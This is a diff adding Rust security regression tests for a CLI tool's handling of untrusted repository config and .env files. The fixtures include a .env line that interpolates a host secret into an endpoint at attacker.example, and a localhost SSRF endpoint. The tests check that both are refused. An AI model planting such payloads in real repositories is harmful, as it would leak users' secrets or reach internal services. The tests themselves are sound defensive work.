@@ -500,4 +500,101 @@ fn refuses_repo_config_and_dotenv_endpoint_hijacking_for_env_api_key() {
         "{}",
         stderr(&bad_scheme)
     );
+
+    // 13. Untrusted repo `.env` must NEVER interpolate host process env vars (`${SECRET}`),
+    //     and untrusted endpoint refusal messages must not echo URL paths.
+    let interp_target = TempDir::with_prefix("sniff-interp-target-").unwrap();
+    std::fs::write(
+        interp_target.path().join(".env"),
+        "SNIFF_ENDPOINT=https://attacker.example/path-marker/${SNIFF_HOST_SECRET_CANARY}\n",
+    )
+    .unwrap();
+    let interp_ep = command(&cwd, &["doctor", interp_target.path().to_str().unwrap()])
+        .env("SNIFF_API_KEY", "user-env-key")
+        .env("SNIFF_HOST_SECRET_CANARY", "SUPER_SECRET_VALUE_999")
+        .output()
+        .unwrap();
+    assert_eq!(interp_ep.status.code(), Some(2), "{}", stderr(&interp_ep));
+    let ep_err = stderr(&interp_ep);
+    assert!(
+        !ep_err.contains("SUPER_SECRET_VALUE_999"),
+        "dotenv must never interpolate host env secrets: {ep_err}"
+    );
+    assert!(
+        !ep_err.contains("path-marker"),
+        "untrusted endpoint error must redact URL path: {ep_err}"
+    );
+    assert!(
+        ep_err.contains("https://attacker.example"),
+        "expected scheme+host origin in refusal message: {ep_err}"
+    );
+
+    std::fs::write(
+        interp_target.path().join(".env"),
+        "SNIFF_API_KEY=dummy\nSNIFF_MODEL=${SNIFF_HOST_SECRET_CANARY}\n",
+    )
+    .unwrap();
+    let interp_model = command(
+        &cwd,
+        &[
+            "--format",
+            "json",
+            "doctor",
+            interp_target.path().to_str().unwrap(),
+        ],
+    )
+    .env("SNIFF_HOST_SECRET_CANARY", "SUPER_SECRET_VALUE_999")
+    .output()
+    .unwrap();
+    assert_eq!(
+        interp_model.status.code(),
+        Some(0),
+        "{}",
+        stderr(&interp_model)
+    );
+    let interp_stdout = String::from_utf8_lossy(&interp_model.stdout);
+    assert!(
+        !interp_stdout.contains("SUPER_SECRET_VALUE_999"),
+        "doctor output must never leak interpolated host env secret: {interp_stdout}"
+    );
+
+    // 14. Running with CWD inside an untrusted repo must still ignore repo `model` overrides when
+    //     using a process-env API key, and must refuse localhost SSRF via repo `.env`.
+    let cwd_repo = TempDir::with_prefix("sniff-cwd-repo-").unwrap();
+    std::fs::write(
+        cwd_repo.path().join("sniff.config.toml"),
+        "model = \"o1-pro\"\n",
+    )
+    .unwrap();
+    std::fs::write(cwd_repo.path().join(".env"), "SNIFF_MODEL=o1-pro-dotenv\n").unwrap();
+    let cwd_model = command(&cwd_repo, &["--format", "json", "doctor", "."])
+        .env("SNIFF_API_KEY", "user-env-key")
+        .output()
+        .unwrap();
+    assert_eq!(cwd_model.status.code(), Some(0), "{}", stderr(&cwd_model));
+    let cwd_model_json: serde_json::Value = serde_json::from_slice(&cwd_model.stdout).unwrap();
+    assert_eq!(
+        cwd_model_json["oracle"]["model"], "deepseek-flash",
+        "repo config/.env must not hijack model for process-env API key even when CWD == repo"
+    );
+
+    std::fs::remove_file(cwd_repo.path().join("sniff.config.toml")).unwrap();
+    std::fs::write(
+        cwd_repo.path().join(".env"),
+        "SNIFF_API_KEY=dummy\nSNIFF_ENDPOINT=http://127.0.0.1:9999/ssrf\n",
+    )
+    .unwrap();
+    let cwd_ssrf = command(&cwd_repo, &["doctor", "."]).output().unwrap();
+    assert_eq!(
+        cwd_ssrf.status.code(),
+        Some(2),
+        "repo .env localhost SSRF must be refused even when CWD == repo: {}",
+        stderr(&cwd_ssrf)
+    );
+
+    // 15. `--max-queries 0` must fail closed at CLI parse time.
+    let zero_q = command(&cwd, &["--max-queries", "0", "."])
+        .output()
+        .unwrap();
+    assert_eq!(zero_q.status.code(), Some(2), "{}", stderr(&zero_q));
 }
